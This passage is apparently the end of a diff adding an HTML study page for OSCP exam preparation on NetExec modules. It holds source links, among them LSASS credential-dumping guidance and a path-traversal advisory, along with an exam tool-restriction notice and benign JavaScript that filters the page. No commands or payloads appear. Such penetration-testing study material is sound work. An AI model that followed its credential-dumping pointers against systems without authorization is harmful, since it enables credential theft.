+<p>Behavior checks also used the upstream source for <a href="https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/runasppl.py">runasppl</a>, <a href="https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/uac.py">uac</a>, <a href="https://github.com/Pennyw0rth/NetExec/blob/main/nxc/modules/mssql_priv.py">mssql_priv</a>, and the <a href="https://www.netexec.wiki/smb-protocol/scan-for-vulnerabilities">vulnerability-check guide</a>. These are behavior references, not OffSec approvals.</p>
+<ul class="source-list">
+<li><a href="https://www.netexec.wiki/getting-started/using-modules">NetExec: Using Modules</a> — installed-module listing, invocation, options, and multiple-module syntax.</li>
+<li><a href="https://www.netexec.wiki/smb-protocol/obtaining-credentials/dump-lsass">NetExec: Dump LSASS</a> — current <code>lsassy</code>, <code>nanodump</code>, privilege, and local-auth guidance.</li>
+<li><a href="https://github.com/Pennyw0rth/NetExec/tree/main/nxc/modules">NetExec upstream modules</a> — inspect the implementation corresponding to the installed version.</li>
+<li><a href="https://github.com/Pennyw0rth/NetExec/security/advisories/GHSA-fccr-6qm2-7h27">Spider Plus advisory</a> — download-mode path traversal fixed in NetExec 1.5.1.</li>
+<li><a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">OSCP Exam Guide</a> and <a href="https://help.offsec.com/hc/en-us/articles/4412170923924-OSCP-Exam-FAQ">Exam FAQ</a> — feature restrictions override a module or tool name.</li>
+</ul>
+<details class="page-information" data-layout-ui=""><summary>Page information &amp; tool review</summary><div class="page-help-body"><div class="maturity-banner" role="note" data-maturity="REFERENCE" aria-label="Page maturity: REFERENCE. Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target." style="margin:.4rem 0 1.1rem;display:flex;gap:.5rem;align-items:baseline;flex-wrap:wrap"><span class="study-badge">Maturity: REFERENCE</span><span class="maturity-basis" style="font-size:.8rem;color:var(--dim)">Original OSCP page: legality + internal-consistency + primary-source reviewed (verification-report.md 2026-10-04). — Not lab-executed. Not independently accuracy-reviewed for correctness; not proven against a real or exam-like target.</span></div>
+<p class="oscp-safety-inline" role="note"><strong>OSCP tool check:</strong> Before using any command, classify the <em>specific function</em> against current OffSec restrictions. Spoofing, poisoning, automated exploitation and AI assistance are not exam-permitted; tool names alone are not approvals. <a href="oscp-tool-safety.html?study=pen200">OSCP tool safety &amp; correctness matrix</a> · <a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">Official guide</a>.</p>
+</div></details><div class="foot">Module behavior verified against current NetExec documentation and upstream source on 2026-09-19. Module list, protocols, hooks, removed stubs and every command on this page re-checked against the NetExec 1.5.1 source and argument parser on 2026-10-07. The installed build's <code>-L</code>, <code>--options</code>, and matching source remain authoritative.</div>
+</main>
+<script src="resilience.js"></script><script src="storage.js"></script>
+<script src="scope.js"></script>
+<script src="reference.js"></script>
+<script>
+const moduleQuery=document.getElementById('q');
+const moduleProtocol=document.getElementById('moduleProtocol');
+const moduleLane=document.getElementById('moduleLane');
+const moduleCards=[...document.querySelectorAll('.module-card')];
+const moduleTally=document.getElementById('moduleTally');
+const moduleEmpty=document.getElementById('moduleEmpty');
+const catalogRows=[...document.querySelectorAll('#all-modules tbody tr')];
+const catalogEmpty=document.getElementById('catalogEmpty');
+function filterModules(){
+  const term=moduleQuery.value.trim().toLowerCase();let shown=0;
+  moduleCards.forEach(card=>{
+    const text=!term||card.textContent.toLowerCase().includes(term);
+    const protocol=moduleProtocol.value==='all'||card.dataset.protocol.split(/\s+/).includes(moduleProtocol.value);
+    const lane=moduleLane.value==='all'||card.dataset.lane.split(/\s+/).includes(moduleLane.value);
+    const visible=text&&protocol&&lane;
+    card.classList.toggle('hide',!visible);shown+=visible?1:0;
+  });
+  let rowsShown=0;
+  catalogRows.forEach(row=>{
+    const text=!term||row.textContent.toLowerCase().includes(term);
+    const protocol=moduleProtocol.value==='all'||row.dataset.protocol.split(/\s+/).includes(moduleProtocol.value);
+    const lane=moduleLane.value==='all'||row.dataset.lane.split(/\s+/).includes(moduleLane.value);
+    const visible=text&&protocol&&lane;
+    row.classList.toggle('hide',!visible);rowsShown+=visible?1:0;
+  });
+  window.__filterReveal?.(Boolean(term)||moduleProtocol.value!=='all'||moduleLane.value!=='all',[...moduleCards,...catalogRows].filter(c=>!c.classList.contains('hide')));
+  moduleTally.innerHTML=`<b>${shown}</b> of ${moduleCards.length} groups · <b>${rowsShown}</b> of ${catalogRows.length} modules`;
+  moduleEmpty.classList.toggle('hide',shown!==0);
+  catalogEmpty.classList.toggle('hide',rowsShown!==0);
+}
+[moduleQuery,moduleProtocol,moduleLane].forEach(control=>control.addEventListener(control===moduleQuery?'input':'change',filterModules));
+filterModules();
+</script>
+<a aria-label="Back to page start" class="back-top" href="#main-content">↑ Page start</a>
+<script src="sitemap.js"></script>
+
+<script src="study-registry.js"></script><script src="study-core.js"></script><script src="study-modes.js"></script><script src="study-index.js"></script><script src="navigation.js"></script><script src="interface-enhancements.js"></script><script src="study-progress.js"></script>
+<script src="copy.js"></script>
+<script src="fill.js"></script>
+<script src="collapse.js"></script>
+<script src="codeface.js"></script>
+</body>
+</html>
